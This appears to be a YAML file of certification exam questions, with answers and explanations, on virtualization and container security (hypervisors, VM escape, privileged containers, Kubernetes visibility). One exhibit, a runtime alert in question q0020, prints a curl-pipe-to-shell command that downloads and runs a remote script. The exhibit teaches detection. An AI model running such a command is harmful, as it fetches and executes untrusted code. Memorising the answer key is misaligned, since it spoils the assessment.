@@ -1,0 +1,583 @@
+certification: ccnacbr-200-201-v1.2
+topic: 1.2.e
+questions:
+- id: ccnacbr-200-201-v1.2-1.2.e-q0001
+  difficulty: easy
+  type: single
+  question: What is the main architectural difference between a virtual machine and a container?
+  choices:
+  - id: A
+    text: Containers share the host operating system kernel, while each VM runs its own guest kernel
+    explanation: Correct. Shared kernel versus separate kernels is the key difference.
+  - id: B
+    text: Containers can only run on physical servers, never inside virtual machines
+    explanation: Incorrect. Containers commonly run inside VMs.
+  - id: C
+    text: There is no difference; the terms mean the same thing
+    explanation: Incorrect. They use different isolation models.
+  - id: D
+    text: Virtual machines share the host kernel with each other, while every container must boot its own full operating system
+      kernel
+    explanation: Incorrect. This reverses the two.
+  answer:
+  - A
+  explanation: A hypervisor isolates VMs, each with its own OS. Containers isolate processes using kernel features (namespaces,
+    cgroups) and share the host kernel, which makes them lighter but changes the isolation boundary.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0002
+  difficulty: easy
+  type: single
+  question: What is a hypervisor?
+  choices:
+  - id: A
+    text: A container image registry that stores application layers for download by orchestrators
+    explanation: Incorrect. That is a registry.
+  - id: B
+    text: Software that creates and runs virtual machines and isolates them from each other
+    explanation: Correct. The hypervisor manages guest VMs.
+  - id: C
+    text: An antivirus engine for Linux servers
+    explanation: Incorrect. That is endpoint protection.
+  - id: D
+    text: A firewall that inspects traffic between data centers
+    explanation: Incorrect. That is a network firewall.
+  answer:
+  - B
+  explanation: Type 1 hypervisors run directly on hardware; type 2 hypervisors run on a host OS. Both isolate guest VMs and
+    are a critical security component.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0003
+  difficulty: easy
+  type: single
+  question: Which kernel features does Linux use to isolate containers?
+  choices:
+  - id: A
+    text: Namespaces and control groups (cgroups)
+    explanation: Correct. Namespaces limit what a process sees; cgroups limit resources.
+  - id: B
+    text: VLANs and VRFs
+    explanation: Incorrect. These are network segmentation features.
+  - id: C
+    text: BitLocker and Secure Boot
+    explanation: Incorrect. These are disk encryption and boot integrity features.
+  - id: D
+    text: NTP and DNS
+    explanation: Incorrect. These are network services.
+  answer:
+  - A
+  explanation: Namespaces isolate process IDs, networking, mounts and users. Cgroups limit CPU, memory and I/O. Security modules
+    such as seccomp, AppArmor or SELinux add further restrictions.
+  references:
+  - https://docs.docker.com/engine/security/
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0004
+  difficulty: easy
+  type: single
+  question: What is a VM escape?
+  choices:
+  - id: A
+    text: A backup of a VM to another data center
+    explanation: Incorrect. That is a backup operation.
+  - id: B
+    text: A user shutting down a VM from inside the guest operating system using the normal power menu
+    explanation: Incorrect. That is normal use.
+  - id: C
+    text: An attack in which code in a guest VM breaks out to the hypervisor or host
+    explanation: Correct. Escape breaks the VM isolation boundary.
+  - id: D
+    text: Moving a VM between hosts with live migration
+    explanation: Incorrect. Live migration is normal operation.
+  answer:
+  - C
+  explanation: VM escape vulnerabilities let a guest affect the hypervisor or other guests. Hypervisor patching and minimal
+    device emulation reduce the risk.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0005
+  difficulty: easy
+  type: single
+  question: Which practice reduces risk from container images?
+  choices:
+  - id: A
+    text: Storing database passwords in the image layers
+    explanation: Incorrect. Secrets in images can be extracted.
+  - id: B
+    text: Running every container as root to avoid permission errors
+    explanation: Incorrect. Root containers increase impact of compromise.
+  - id: C
+    text: Always using the "latest" tag from any public registry without checking who published the image
+    explanation: Incorrect. Unverified images can be malicious or outdated.
+  - id: D
+    text: Scanning images for known vulnerabilities before deployment
+    explanation: Correct. Image scanning finds vulnerable packages early.
+  answer:
+  - D
+  explanation: Use trusted base images, scan for vulnerabilities, sign images, keep them minimal and keep secrets out of image
+    layers.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0006
+  difficulty: easy
+  type: single
+  question: What is VM sprawl?
+  choices:
+  - id: A
+    text: Encrypting VMs with different keys
+    explanation: Incorrect. Key management is unrelated.
+  - id: B
+    text: A hypervisor feature that spreads one VM across several physical hosts to improve performance
+    explanation: Incorrect. That is not sprawl.
+  - id: C
+    text: Running containers inside virtual machines
+    explanation: Incorrect. That is a common design, not sprawl.
+  - id: D
+    text: Uncontrolled growth of VMs that are forgotten, unpatched or unowned
+    explanation: Correct. Sprawl creates unmanaged attack surface.
+  answer:
+  - D
+  explanation: Easy creation of VMs can lead to many unmanaged systems. Inventory, ownership tags and lifecycle processes
+    keep virtual environments under control.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0007
+  difficulty: medium
+  type: single
+  question: Why does a kernel vulnerability on a container host have a wider impact than the same vulnerability inside one
+    VM guest?
+  choices:
+  - id: A
+    text: VMs have no kernel at all, so they cannot be affected by kernel vulnerabilities
+    explanation: Incorrect. Each VM has its own kernel.
+  - id: B
+    text: Containers cannot be patched, so kernel flaws on hosts are never fixed by any vendor
+    explanation: Incorrect. Hosts and images can be patched.
+  - id: C
+    text: Container hosts never run firewalls
+    explanation: Incorrect. Hosts can run firewalls.
+  - id: D
+    text: All containers share the host kernel, so a kernel exploit from one container can affect every container on that
+      host
+    explanation: Correct. The shared kernel is a single point of failure.
+  answer:
+  - D
+  explanation: The shared kernel is why container breakout matters. Patching hosts, minimal host OSes, seccomp profiles and
+    non-root containers reduce exposure.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0008
+  difficulty: medium
+  type: single
+  question: A developer runs a container with the --privileged flag. What is the security concern?
+  choices:
+  - id: A
+    text: The container image becomes encrypted
+    explanation: Incorrect. Privileged mode does not encrypt images.
+  - id: B
+    text: The container gets broad access to host devices and kernel capabilities, which makes breakout much easier
+    explanation: Correct. Privileged mode removes most isolation.
+  - id: C
+    text: The container cannot use the network
+    explanation: Incorrect. Network access is not removed.
+  - id: D
+    text: The container will only be able to run read-only workloads and cannot write any data to disk at all
+    explanation: Incorrect. Privileged mode grants more, not less.
+  answer:
+  - B
+  explanation: Privileged containers have almost all capabilities and device access. They should be avoided or tightly controlled
+    with policy enforcement in the orchestrator.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0009
+  difficulty: medium
+  type: single
+  question: Which visibility challenge is typical for container environments?
+  choices:
+  - id: A
+    text: Containers can only be monitored from the physical switch
+    explanation: Incorrect. Node and orchestrator telemetry is available.
+  - id: B
+    text: Containers never generate any logs because they do not run a full operating system
+    explanation: Incorrect. Containers write logs to stdout or files.
+  - id: C
+    text: Containers always use static IP addresses that never change, which makes tracking trivial
+    explanation: Incorrect. Container IPs often change.
+  - id: D
+    text: Containers are short-lived, so logs and evidence disappear when they stop unless sent off the host
+    explanation: Correct. Ephemeral workloads lose local data.
+  answer:
+  - D
+  explanation: Container IPs and names change constantly. Central log forwarding, orchestrator audit logs and labels that
+    map traffic to workloads are needed for investigations.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0010
+  difficulty: medium
+  type: multiple
+  question: Which statements about virtual environment security are true? (Choose two.)
+  choices:
+  - id: A
+    text: A hypervisor needs no patching because it is protected by the guest antivirus
+    explanation: Incorrect. Hypervisors must be patched.
+  - id: B
+    text: Snapshots are always safe to keep forever because they contain no sensitive data
+    explanation: Incorrect. Snapshots can contain memory and secrets.
+  - id: C
+    text: VMs on the same hypervisor cannot communicate with each other under any configuration
+    explanation: Incorrect. Virtual switches connect them.
+  - id: D
+    text: Traffic between VMs on the same host may never reach a physical network sensor
+    explanation: Correct. East-west traffic can stay inside the virtual switch.
+  - id: E
+    text: The hypervisor management interface is a high-value target and should be on a restricted management network
+    explanation: Correct. Compromise of it controls all guests.
+  answer:
+  - D
+  - E
+  explanation: Protect management planes, monitor virtual switch traffic (virtual taps, distributed firewalls) and treat snapshots
+    as sensitive data.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0011
+  difficulty: medium
+  type: single
+  question: A SOC investigates traffic logged at the perimeter as coming from a Kubernetes worker node's IP address. Why is
+    it hard to identify the responsible workload?
+  choices:
+  - id: A
+    text: Many pods share the node IP through source NAT, so the node address hides which pod made the connection
+    explanation: Correct. SNAT on egress collapses many pods into one address.
+  - id: B
+    text: Worker nodes never send traffic to the internet
+    explanation: Incorrect. Nodes and pods can reach the internet.
+  - id: C
+    text: Kubernetes encrypts all IP headers, so the perimeter firewall cannot read any addresses at all
+    explanation: Incorrect. IP headers are not encrypted by Kubernetes.
+  - id: D
+    text: Pods have no IP addresses
+    explanation: Incorrect. Pods have IPs inside the cluster network.
+  answer:
+  - A
+  explanation: Correlating perimeter logs with CNI flow logs, node conntrack data or service mesh telemetry maps traffic back
+    to pods and namespaces.
+  references:
+  - https://kubernetes.io/docs/concepts/security/
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0012
+  difficulty: medium
+  type: single
+  question: Which control limits the blast radius if one container is compromised?
+  choices:
+  - id: A
+    text: Mounting the host's Docker socket into every container so containers can manage each other easily
+    explanation: Incorrect. Docker socket access gives host control.
+  - id: B
+    text: Sharing the host PID namespace with all containers
+    explanation: Incorrect. This exposes host processes.
+  - id: C
+    text: Running containers as non-root with a read-only root filesystem and dropped capabilities
+    explanation: Correct. Least privilege limits what an attacker can do.
+  - id: D
+    text: Disabling the orchestrator's network policies
+    explanation: Incorrect. Network policies limit lateral movement.
+  answer:
+  - C
+  explanation: Least-privilege container settings, network policies and namespace separation keep a compromise from spreading
+    to other workloads or the host.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0013
+  difficulty: medium
+  type: single
+  question: Why can VM snapshots be a security risk?
+  choices:
+  - id: A
+    text: They prevent the hypervisor from booting any other VMs until they are deleted by an administrator
+    explanation: Incorrect. Snapshots do not block other VMs.
+  - id: B
+    text: They may contain sensitive memory contents and old unpatched states that can be restored
+    explanation: Correct. Snapshots preserve secrets and vulnerabilities.
+  - id: C
+    text: They make VMs immune to ransomware
+    explanation: Incorrect. Snapshots can help recovery but are not immunity, and can be deleted by attackers.
+  - id: D
+    text: They automatically disable the VM firewall
+    explanation: Incorrect. Snapshots do not change firewall settings.
+  answer:
+  - B
+  explanation: Snapshots capture disk and sometimes memory. Protect them with access control and encryption, and track them
+    so outdated states are not restored without patching.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0014
+  difficulty: medium
+  type: single
+  question: A container image scan reports the following. What is the best action?
+  exhibit: |
+    image: registry.corp.example.com/web:1.4
+    base:  debian:10 (end of life)
+    CRITICAL  openssl  CVE-2026-0001  fixed in 1.1.1x
+    HIGH      libxml2  CVE-2026-0002  fixed in 2.9.14
+  choices:
+  - id: A
+    text: Ignore the report because containers are isolated from the host
+    explanation: Incorrect. Vulnerable libraries can still be exploited.
+  - id: B
+    text: Rebuild the image on a supported base with fixed packages and redeploy
+    explanation: Correct. Containers are fixed by rebuilding, not by patching in place.
+  - id: C
+    text: Delete the registry
+    explanation: Incorrect. That removes all images and does not fix the issue.
+  - id: D
+    text: Log in to every running container and run apt upgrade manually, then leave the image unchanged
+    explanation: Incorrect. Changes are lost when containers restart and drift from the image.
+  answer:
+  - B
+  explanation: Containers should be immutable. Fix vulnerabilities by updating the Dockerfile or base image, rebuilding, scanning
+    again and redeploying.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0015
+  difficulty: medium
+  type: single
+  question: Which component in Kubernetes enforces which pods may talk to each other at the network level?
+  choices:
+  - id: A
+    text: The container image registry, which decides which pods can download images and talk to each other
+    explanation: Incorrect. Registries store images.
+  - id: B
+    text: NetworkPolicy resources enforced by the CNI plugin
+    explanation: Correct. NetworkPolicy defines allowed pod traffic.
+  - id: C
+    text: The kubelet log level
+    explanation: Incorrect. Logging does not control traffic.
+  - id: D
+    text: The etcd backup schedule
+    explanation: Incorrect. Backups do not control traffic.
+  answer:
+  - B
+  explanation: By default, pods can often talk to all other pods. NetworkPolicy (enforced by a supporting CNI) restricts traffic,
+    providing micro-segmentation.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0016
+  difficulty: hard
+  type: single
+  question: During an investigation, a SOC finds that a compromised container had the host's /var/run/docker.sock mounted.
+    Why is this critical?
+  choices:
+  - id: A
+    text: The socket only exposes container logs in read-only mode and provides no ability to start containers
+    explanation: Incorrect. The socket gives full API access.
+  - id: B
+    text: The socket encrypts traffic between containers
+    explanation: Incorrect. It does not encrypt traffic.
+  - id: C
+    text: It means the container was scanned for vulnerabilities
+    explanation: Incorrect. Socket mounts are unrelated to scanning.
+  - id: D
+    text: The attacker can use the Docker API to start a privileged container and take control of the host
+    explanation: Correct. Socket access equals root on the host.
+  answer:
+  - D
+  explanation: Mounting the container runtime socket gives full control of the runtime, which is effectively root on the node.
+    It should be avoided or strictly controlled.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0017
+  difficulty: hard
+  type: single
+  question: A security architect wants to monitor traffic between VMs on the same ESXi-style host. Which approach provides
+    that visibility?
+  choices:
+  - id: A
+    text: A virtual tap or port mirroring on the virtual switch, or a distributed firewall that logs flows
+    explanation: Correct. The monitoring point must be inside the virtual network.
+  - id: B
+    text: A physical SPAN port on the top-of-rack switch, because it sees all VM-to-VM traffic on every host in the rack
+    explanation: Incorrect. Traffic between VMs on one host does not reach the physical switch.
+  - id: C
+    text: A NetFlow export from the internet edge router
+    explanation: Incorrect. The edge router does not see host-internal traffic.
+  - id: D
+    text: An antivirus scan of the hypervisor's datastore once a week
+    explanation: Incorrect. File scans do not show traffic.
+  answer:
+  - A
+  explanation: Virtual environments create network paths invisible to physical sensors. Virtual switch mirroring, distributed
+    firewalls and host-level flow logs fill that gap.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0018
+  difficulty: hard
+  type: multiple
+  question: Which statements about containers and security are true? (Choose two.)
+  choices:
+  - id: A
+    text: Runtime security tools can alert when a container starts an unexpected process, such as a shell
+    explanation: Correct. Runtime detection spots behavior that differs from the image's purpose.
+  - id: B
+    text: Image signing helps ensure that only images built by the trusted pipeline are deployed
+    explanation: Correct. Signatures verify origin and integrity.
+  - id: C
+    text: Containers provide stronger isolation than VMs in every case because they are smaller
+    explanation: Incorrect. Shared-kernel isolation is generally weaker than hypervisor isolation.
+  - id: D
+    text: Secrets placed in environment variables of an image are encrypted automatically by the runtime
+    explanation: Incorrect. Environment variables are visible to anyone who inspects the container.
+  - id: E
+    text: Containers do not need vulnerability management because they are rebuilt often
+    explanation: Incorrect. Rebuilds must include patched packages.
+  answer:
+  - A
+  - B
+  explanation: Supply chain controls (signing, scanning) and runtime detection together secure container workloads. Isolation
+    is weaker than VMs, so least privilege matters.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0019
+  difficulty: hard
+  type: single
+  question: A company runs sensitive and public-facing workloads as containers on the same Kubernetes nodes. Which design
+    best reduces cross-workload risk?
+  choices:
+  - id: A
+    text: Separate sensitive workloads onto dedicated node pools with strict network policies and admission controls
+    explanation: Correct. Separation reduces impact of a shared-kernel breakout.
+  - id: B
+    text: Use only one namespace for all workloads so policies are simpler
+    explanation: Incorrect. One namespace removes separation.
+  - id: C
+    text: Keep them together but give every container the privileged flag so that monitoring tools can see all processes
+    explanation: Incorrect. Privileged containers increase risk.
+  - id: D
+    text: Disable Kubernetes RBAC so administrators can respond faster
+    explanation: Incorrect. RBAC limits who can change workloads.
+  answer:
+  - A
+  explanation: Node isolation, namespaces, network policies, admission control (for example, disallowing privileged pods)
+    and RBAC create layered separation in a cluster.
+  references:
+  - https://kubernetes.io/docs/reference/access-authn-authz/rbac/
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0020
+  difficulty: hard
+  type: single
+  question: An analyst sees this runtime alert from a container security sensor. What is the most likely explanation?
+  exhibit: |
+    rule: Terminal shell in container
+    container: payments-api-7f9c (image payments-api:3.2)
+    proc: /bin/sh -c "curl http://198.51.100.9/x.sh | sh"
+    parent: java
+  choices:
+  - id: A
+    text: The image registry is synchronising layers
+    explanation: Incorrect. Registry sync does not run inside the container.
+  - id: B
+    text: A developer is running a routine health check from the image's original entrypoint script, which is expected
+    explanation: Incorrect. Health checks do not download and pipe scripts from external addresses.
+  - id: C
+    text: The application was exploited, and the attacker is downloading and running a second-stage script
+    explanation: Correct. A Java process spawning a shell that pipes a download into sh is post-exploitation.
+  - id: D
+    text: Kubernetes is scaling the deployment
+    explanation: Incorrect. Scaling does not spawn shells inside existing containers.
+  answer:
+  - C
+  explanation: Runtime sensors detect behavior that differs from a container's normal profile. The response is to isolate
+    the pod, preserve evidence and check the image and application for the exploited flaw.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0021
+  difficulty: hard
+  type: single
+  question: Why are traditional host-based forensic methods harder to apply in container environments?
+  choices:
+  - id: A
+    text: Container file systems are always encrypted with keys that only the cloud provider can access during an incident
+    explanation: Incorrect. Container layers are not normally encrypted that way.
+  - id: B
+    text: Container processes do not appear in the host process list
+    explanation: Incorrect. Host tools can see container processes.
+  - id: C
+    text: Containers are replaced quickly and their writable layer disappears, so evidence must be captured promptly or collected
+      centrally
+    explanation: Correct. Ephemeral storage limits post-incident analysis.
+  - id: D
+    text: Containers do not use files
+    explanation: Incorrect. Containers have file systems built from image layers.
+  answer:
+  - C
+  explanation: Forensic readiness for containers means central logging, runtime event capture and the ability to snapshot
+    or checkpoint a suspicious container before it is destroyed.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
+- id: ccnacbr-200-201-v1.2-1.2.e-q0022
+  difficulty: hard
+  type: single
+  question: Which virtualization-specific threat involves one tenant's VM inferring data from another tenant's VM on the same
+    physical host?
+  choices:
+  - id: A
+    text: A phishing email sent to the hypervisor administrator asking for the root password by telephone
+    explanation: Incorrect. That is social engineering, not a cross-VM threat.
+  - id: B
+    text: An expired TLS certificate on the tenant's web server
+    explanation: Incorrect. Certificate expiry does not leak data between VMs.
+  - id: C
+    text: A side-channel attack using shared hardware resources such as CPU caches
+    explanation: Correct. Shared hardware can leak information between tenants.
+  - id: D
+    text: A misconfigured DNS record
+    explanation: Incorrect. DNS errors do not leak memory between VMs.
+  answer:
+  - C
+  explanation: Side channels (for example, cache timing attacks) can cross VM boundaries on shared hardware. Mitigations include
+    microcode and hypervisor patches, core isolation and dedicated hosts for sensitive workloads.
+  references:
+  - https://csrc.nist.gov/pubs/sp/800/190/final
+  - https://csrc.nist.gov/pubs/sp/800/125/final
+  source: original
